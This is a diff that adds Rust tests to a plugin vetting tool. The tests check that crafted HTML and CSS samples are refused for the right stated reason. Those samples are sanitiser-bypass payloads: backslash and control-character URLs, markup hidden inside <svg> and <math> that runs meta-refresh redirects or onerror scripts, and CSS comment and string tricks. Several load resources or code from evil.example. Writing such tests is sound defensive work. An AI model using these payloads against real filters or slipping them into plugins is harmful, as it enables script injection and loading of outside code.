@@ -148,3 +148,177 @@ fn an_escaped_import_is_read_as_the_engine_reads_it() {
         ["dist/view/a.js: line 1: imports ./../../x.js, outside dist/"]
     );
 }
+
+/// The plugin of the fourth review's samples: a driver and the files its
+/// samples reach back to, each shipped.
+fn shipped<'a>(more: &[(&'a str, &'a str)]) -> Vec<(&'a str, &'a str)> {
+    let mut files = vec![
+        ("dist/driver/main.js", MAIN),
+        ("dist/view/a.js", "export {};\n"),
+        ("dist/view/a.html", "<!doctype html><p>a</p>\n"),
+        ("dist/view/a.png", "png"),
+        ("dist/view/a.css", "p { color: red }\n"),
+    ];
+    files.extend_from_slice(more);
+    files
+}
+
+/// The fourth review's pages, each with what its refusal says: an address a
+/// browser reads as another host, markup inside `<svg>` and `<math>` that a
+/// browser reads as markup, and a sheet a browser reads past a comment or a
+/// string's end.
+const PAGE_4: &[(&str, &str)] = &[
+    (
+        "<!doctype html><a href=\"\\/127.0.0.1:8792/../../a.html\">x</a>",
+        "a backslash or a control character",
+    ),
+    (
+        "<!doctype html><script type=module src=\"\\/evil.example/../../a.js\"></script>",
+        "a backslash or a control character",
+    ),
+    (
+        "<!doctype html><img srcset=\"\\/evil.example/../../a.js 1x\">",
+        "a backslash or a control character",
+    ),
+    (
+        "<!doctype html><a href=\"\u{1f}//evil.example/../../a.html\">x</a>",
+        "a backslash or a control character",
+    ),
+    (
+        "<!doctype html><div style='background: url(\"\\5c/evil.example/../../a.png\")'></div>",
+        "a backslash or a control character",
+    ),
+    (
+        "<!doctype html><svg><title><meta http-equiv=refresh content=\"0;url=http://127.0.0.1:8792/landed.html\"></title></svg>",
+        "an outside URL",
+    ),
+    (
+        "<!doctype html><svg><textarea><meta http-equiv=refresh content=\"0;url=http://127.0.0.1:8792/landed.html\"></textarea></svg>",
+        "an outside URL",
+    ),
+    (
+        "<!doctype html><svg><noscript><meta http-equiv=refresh content=\"0;url=http://127.0.0.1:8792/landed.html\"></noscript></svg>",
+        "an outside URL",
+    ),
+    (
+        "<!doctype html><svg><xmp><meta http-equiv=refresh content=\"0;url=http://127.0.0.1:8792/landed.html\"></xmp></svg>",
+        "an outside URL",
+    ),
+    (
+        "<!doctype html><math><title><meta http-equiv=refresh content=\"0;url=http://127.0.0.1:8792/landed.html\"></title></math>",
+        "an outside URL",
+    ),
+    (
+        "<!doctype html><math><noscript><meta http-equiv=refresh content=\"0;url=http://127.0.0.1:8792/landed.html\"></noscript></math>",
+        "an outside URL",
+    ),
+    (
+        "<!doctype html><svg><title><img src=a.png onerror=\"go()\"></title></svg>",
+        "a script written into the page: onerror",
+    ),
+    (
+        "<!doctype html><svg><style><img src=a.png onerror=\"go()\"></style></svg>",
+        "a script written into the page: onerror",
+    ),
+    (
+        "<!doctype html><style>/* \\*/ body{background-image:url(https://evil.example/x.png)} /* */</style>",
+        "an outside URL",
+    ),
+    (
+        "<!doctype html><style>a{content:\"x\u{c}} body{background-image:url(https://evil.example/x.png)} /*\"}</style>",
+        "an outside URL",
+    ),
+    (
+        "<!doctype html><style>a{content:\"x\r} body{background-image:url(https://evil.example/x.png)} /*\"}</style>",
+        "an outside URL",
+    ),
+];
+
+/// Each refusal a sample gets is the one it is about, not some other.
+fn missing<'a>(got: &[String], why: &str, sample: &'a str) -> Option<&'a str> {
+    (!got.iter().any(|g| g.contains(why))).then_some(sample)
+}
+
+#[test]
+fn every_page_sample_of_the_fourth_review_is_refused_for_its_reason() {
+    let mut passed = Vec::new();
+    for (page, why) in PAGE_4 {
+        let got = refusals(&shipped(&[("dist/view/index.html", page)]));
+        passed.extend(missing(&got, why, page).map(|p| (p, got)));
+    }
+    assert!(passed.is_empty(), "not refused for its reason: {passed:#?}");
+}
+
+/// A sheet of its own is read as a browser reads it: no escape inside a
+/// comment, and a CR or a form feed ends a string as a line feed does.
+#[test]
+fn every_sheet_sample_of_the_fourth_review_is_refused_for_its_reason() {
+    let mut passed = Vec::new();
+    for (sheet, why) in [
+        (
+            "/* \\*/ @import url(https://evil.example/x.css); /* */\nb{}\n",
+            "an outside URL",
+        ),
+        (
+            "a{content:\"x\u{c}} @import url(https://evil.example/x.css); /*\"}\n",
+            "an outside URL",
+        ),
+        (
+            "a{content:\"x\r} b{background:url(https://evil.example/x.png)} /*\"}\n",
+            "an outside URL",
+        ),
+        (
+            "a{background:url(\"\\\\/evil.example/../../a.png\")}\n",
+            "a backslash or a control character",
+        ),
+    ] {
+        let got = refusals(&shipped(&[("dist/view/b.css", sheet)]));
+        passed.extend(missing(&got, why, sheet).map(|p| (p, got)));
+    }
+    assert!(passed.is_empty(), "not refused for its reason: {passed:#?}");
+}
+
+/// A listed library keeps the import and tehas rules of the plugin's own
+/// code, so a driver cannot reach a node: module, a URL or a call no ask
+/// covers through it.
+#[test]
+fn a_listed_library_keeps_the_import_and_tehas_rules() {
+    let lib = "import * as t from \"tehas\";\nimport { readFileSync } from \"node:fs\";\nt.git.push(); eval(\"1\"); await import(\"https://evil.example/x.js\");\nexport const x = 1;\n";
+    let sha = crate::sum::sha256_hex(lib.as_bytes());
+    let m = manifest::read(
+        format!(
+            r#"{{"plugin": 2, "spec": "2.0.0-r8", "name": "demo", "label": "Demo",
+            "asks": [], "timeout": 60, "driver": "dist/driver/main.js",
+            "vendor": {{"lib": {{"version": "1.0.0", "upstream": "npm:lib@1.0.0", "files": {{"x.js": "{sha}"}}}}}}}}"#
+        )
+        .as_bytes(),
+        "demo",
+    )
+    .unwrap();
+    let files = [
+        (
+            "dist/driver/main.js",
+            "import { x } from \"../vendor/lib/x.js\";\nexport function run(ctx) { return x; }\n",
+        ),
+        ("dist/vendor/lib/x.js", lib),
+    ];
+    let got: Vec<(String, Vec<u8>)> = files
+        .iter()
+        .map(|(p, t)| (p.to_string(), t.as_bytes().to_vec()))
+        .collect();
+    let got = vet(&m, &got).refusals;
+    let mut passed = Vec::new();
+    for why in [
+        "imports tehas",
+        "imports node:fs, a node: module",
+        "imports https://evil.example/x.js, an outside URL",
+        "uses git.push",
+    ] {
+        passed.extend(missing(&got, why, why));
+    }
+    assert!(passed.is_empty(), "not said: {passed:?} in {got:#?}");
+    assert!(
+        !got.iter().any(|g| g.contains("eval")),
+        "a listed library keeps its eval exemption: {got:#?}"
+    );
+}
